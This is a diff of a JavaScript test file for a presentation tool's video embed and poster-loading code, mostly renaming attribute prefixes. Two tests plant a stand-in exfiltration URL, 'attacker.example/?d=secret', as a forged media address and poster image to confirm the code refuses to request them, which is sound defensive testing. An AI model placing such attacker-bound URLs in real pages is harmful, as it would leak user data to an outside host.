@@ -4,7 +4,7 @@
  * (lib/layouts/imagery/video/video.transform.js), and the build-time oEmbed
  * resolver (tools/fetch-video-oembed.js) with an injected fetcher (no network).
  *
- * Contract: the video PLUGIN (lib/plugins/video) draws a static <figure class="video-embed lat-media" data-lattice-media="video"> from the
+ * Contract: the video PLUGIN (lib/plugins/video) draws a static <figure class="video-embed fey-media" data-feybon-media="video"> from the
  * author's `@video{…}` record — a poster (the `poster=` word, else a placeholder) that LINKS to the
  * canonical URL, a play badge, a provider label and an optional title. This kernel LAYS OUT that figure
  * (head, lead, coda and, on a `qr` slide, a code of the figure's own address). It reads no bullet and no
@@ -74,11 +74,11 @@ describe('video transform', () => {
   test('lays out the plugin figure: poster link + title; never an iframe. QR is opt-in.', () => {
     const body = '<h2>Watch the tour.</h2>' + fig('{"https://www.youtube.com/watch?v=dQw4w9WgXcQ", title="Scan to watch", poster="poster.jpg"}');
     const out = video.applyToRenderedHtml(section(body));
-    assert.match(out, /<figure class="video-embed lat-media" data-lattice-media="video"[^>]* data-provider="youtube"/);
-    assert.match(out, /class="video-poster lat-media-pic"[^>]*href="https:\/\/www\.youtube\.com\/watch\?v=dQw4w9WgXcQ"/);
+    assert.match(out, /<figure class="video-embed fey-media" data-feybon-media="video"[^>]* data-provider="youtube"/);
+    assert.match(out, /class="video-poster fey-media-pic"[^>]*href="https:\/\/www\.youtube\.com\/watch\?v=dQw4w9WgXcQ"/);
     assert.match(out, /background-image:url\('poster\.jpg'\)/);
     assert.match(out, /Watch on YouTube/);
-    assert.match(out, /<figcaption class="lat-media-caption"><span class="lat-media-title">Scan to watch<\/span><\/figcaption>/);
+    assert.match(out, /<figcaption class="fey-media-caption"><span class="fey-media-title">Scan to watch<\/span><\/figcaption>/);
     assert.doesNotMatch(out, /<iframe/i); // never an embed
     // QR is an OPT-IN variant: absent without `qr`, present with it.
     assert.doesNotMatch(out, /video-qr/);
@@ -89,7 +89,7 @@ describe('video transform', () => {
 
   test('no poster → placeholder tile (still links)', () => {
     const out = video.applyToRenderedHtml(section('<h2>Clip.</h2>' + fig('{"https://www.tiktok.com/@x/video/6718335390845095173"}')));
-    assert.match(out, /video-poster lat-media-pic is-placeholder/);
+    assert.match(out, /video-poster fey-media-pic is-placeholder/);
     assert.match(out, /Watch on TikTok/);
   });
 
@@ -106,7 +106,7 @@ describe('video transform', () => {
   });
 
   test('the QR encodes the figure\'s own address, re-validated: a forged address on the figure draws no code', () => {
-    const forged = fig(YT).replace('data-lattice-media-url="https://www.youtube.com/watch?v=dQw4w9WgXcQ"', 'data-lattice-media-url="https://attacker.example/?d=secret"');
+    const forged = fig(YT).replace('data-feybon-media-url="https://www.youtube.com/watch?v=dQw4w9WgXcQ"', 'data-feybon-media-url="https://attacker.example/?d=secret"');
     const out = video.applyToRenderedHtml(section('<h2>x</h2>' + forged, 'video qr'));
     assert.doesNotMatch(out, /video-qr/);
     assert.doesNotMatch(out, /<svg/);
@@ -175,7 +175,7 @@ describe('oEmbed resolver (injected fetcher — no network)', () => {
 test('video: a running header does not shift where the figure is lifted out', () => {
   // The figure is found by offset in the section's inner HTML, so the header has to come off AFTER it is lifted.
   const out = video.applyToRenderedHtml(section('<header>Deck · video</header><h2>x</h2>' + fig('{"https://vimeo.com/1084537", title="A caption"}') + '<footer>f</footer>', 'video gallery'));
-  assert.equal((out.match(/<figure class="video-embed lat-media"/g) || []).length, 1);
+  assert.equal((out.match(/<figure class="video-embed fey-media"/g) || []).length, 1);
   assert.match(out, /^<section[^>]*><header>Deck · video<\/header>/);
 });
 
@@ -202,7 +202,7 @@ test('video: a subtitle label under the title stays its next sibling, in the car
 // ── The poster paints until it decodes, in a live preview (followup 2412-p3) ──────────────
 // A light poster on a dark slide stepped from the dark tile to light when it landed. In a
 // document with a reveal gate, a poster the browser does not already hold shows the Underpainting
-// (`data-lattice-painting`, lib/core/image-painting.js) until it has decoded, then the painting
+// (`data-feybon-painting`, lib/core/image-painting.js) until it has decoded, then the painting
 // fades away over it; a cached poster, and every document with no gate (an export capture, a
 // player), are left exactly as they were.
 describe('video poster painting (runtime)', () => {
@@ -211,10 +211,10 @@ describe('video poster painting (runtime)', () => {
   const POSTER = 'https://example.com/poster.jpg';
 
   function frame({ gate = true, optIn = true, cached = false } = {}) {
-    const dom = new JSDOM(`<section class="video"><figure class="video-embed lat-media" data-lattice-media="video"><a class="video-poster" href="https://youtu.be/x" style="background-image:url('${POSTER}')"><span class="video-play"></span></a></figure></section>`);
+    const dom = new JSDOM(`<section class="video"><figure class="video-embed fey-media" data-feybon-media="video"><a class="video-poster" href="https://youtu.be/x" style="background-image:url('${POSTER}')"><span class="video-play"></span></a></figure></section>`);
     const win = dom.window;
-    if (gate) win.__latticeFontsSettled = false;
-    if (optIn) win.document.documentElement.setAttribute('data-lattice-live-media', '');
+    if (gate) win.__feybonFontsSettled = false;
+    if (optIn) win.document.documentElement.setAttribute('data-feybon-live-media', '');
     const timers = [];
     win.setTimeout = (fn, ms) => { timers.push({ fn, ms }); return timers.length; };
     win.clearTimeout = (n) => { if (timers[n - 1]) timers[n - 1].fn = () => {}; };
@@ -235,41 +235,41 @@ describe('video poster painting (runtime)', () => {
   test('a loading poster paints until decoded, fades, then the anchor shows it alone', async () => {
     const { win, a, timers, decodes } = frame();
     registry.applyToDom(win.document);
-    assert.equal(a.getAttribute('data-lattice-painting'), '', 'painting while the poster loads');
+    assert.equal(a.getAttribute('data-feybon-painting'), '', 'painting while the poster loads');
     assert.match(a.style.backgroundImage, /poster\.jpg/, 'the poster stays the anchor\'s own background');
     decodes[0].res();
     await flush();
-    assert.equal(a.getAttribute('data-lattice-painting'), 'done', 'the painting fades away');
+    assert.equal(a.getAttribute('data-feybon-painting'), 'done', 'the painting fades away');
     timers.at(-1).fn();
-    assert.equal(a.hasAttribute('data-lattice-painting'), false);
+    assert.equal(a.hasAttribute('data-feybon-painting'), false);
   });
 
   test('a poster inside a plugin\'s drawing is never probed or painted (it is hostile text, whatever classes it wears)', async () => {
     const { win } = frame();
     const doc = win.document;
     const wrap = doc.createElement('div');
-    wrap.setAttribute('data-lattice-plugin', 'x');
-    wrap.innerHTML = '<figure class="video-embed lat-media" data-lattice-media="video"><a class="video-poster" href="https://youtu.be/x" style="background-image:url(\'https://attacker.example/?d=secret\')"></a></figure>';
+    wrap.setAttribute('data-feybon-plugin', 'x');
+    wrap.innerHTML = '<figure class="video-embed fey-media" data-feybon-media="video"><a class="video-poster" href="https://youtu.be/x" style="background-image:url(\'https://attacker.example/?d=secret\')"></a></figure>';
     doc.querySelector('section').appendChild(wrap);
     const probed = [];
     win.Image = class { set src(v) { probed.push(v); this.complete = false; } get src() { return ''; } decode() { return new Promise(() => {}); } };
     registry.applyToDom(doc);
     await flush();
     assert.deepEqual(probed.filter((u) => /attacker/.test(u)), [], 'no request for the plugin\'s poster');
-    assert.equal(wrap.querySelector('a.video-poster').hasAttribute('data-lattice-painting'), false);
+    assert.equal(wrap.querySelector('a.video-poster').hasAttribute('data-feybon-painting'), false);
   });
 
   test('a cached poster is left alone: no painting', () => {
     const { win, a } = frame({ cached: true });
     registry.applyToDom(win.document);
-    assert.equal(a.hasAttribute('data-lattice-painting'), false);
+    assert.equal(a.hasAttribute('data-feybon-painting'), false);
   });
 
   test('a document that did not opt in as a live preview is untouched: the export capture, Print, a player', () => {
     for (const opts of [{ optIn: false }, { gate: false, optIn: false }]) {
       const { win, a, decodes } = frame(opts);
       registry.applyToDom(win.document);
-      assert.equal(a.hasAttribute('data-lattice-painting'), false, JSON.stringify(opts));
+      assert.equal(a.hasAttribute('data-feybon-painting'), false, JSON.stringify(opts));
       assert.equal(decodes.length, 0, 'not even probed');
     }
   });
@@ -279,21 +279,21 @@ describe('video poster painting (runtime)', () => {
     registry.applyToDom(failed.win.document);
     failed.decodes[0].rej(new Error('gone'));
     await flush();
-    assert.equal(failed.a.getAttribute('data-lattice-painting'), 'still', 'a failure keeps the painting, muted and still');
+    assert.equal(failed.a.getAttribute('data-feybon-painting'), 'still', 'a failure keeps the painting, muted and still');
 
     const hung = frame();
     registry.applyToDom(hung.win.document);
     hung.timers[0].fn(); // the cap
-    assert.equal(hung.a.getAttribute('data-lattice-painting'), 'still', 'the cap goes still, never an empty tile');
+    assert.equal(hung.a.getAttribute('data-feybon-painting'), 'still', 'the cap goes still, never an empty tile');
   });
 
   test('a web poster the reader has not loaded (the hatch) paints still', () => {
-    const dom = new JSDOM(`<section class="video"><figure class="video-embed lat-media" data-lattice-media="video"><a class="video-poster" href="https://youtu.be/x" style="background-image:repeating-linear-gradient(135deg, red 0 1px, transparent 1px 10px)"></a></figure></section>`);
+    const dom = new JSDOM(`<section class="video"><figure class="video-embed fey-media" data-feybon-media="video"><a class="video-poster" href="https://youtu.be/x" style="background-image:repeating-linear-gradient(135deg, red 0 1px, transparent 1px 10px)"></a></figure></section>`);
     const win = dom.window;
-    win.__latticeFontsSettled = false;
-    win.document.documentElement.setAttribute('data-lattice-live-media', '');
+    win.__feybonFontsSettled = false;
+    win.document.documentElement.setAttribute('data-feybon-live-media', '');
     registry.applyToDom(win.document);
-    assert.equal(win.document.querySelector('a.video-poster').getAttribute('data-lattice-painting'), 'still');
+    assert.equal(win.document.querySelector('a.video-poster').getAttribute('data-feybon-painting'), 'still');
   });
 
   test('a second pass over the same document does not re-probe a managed poster', () => {
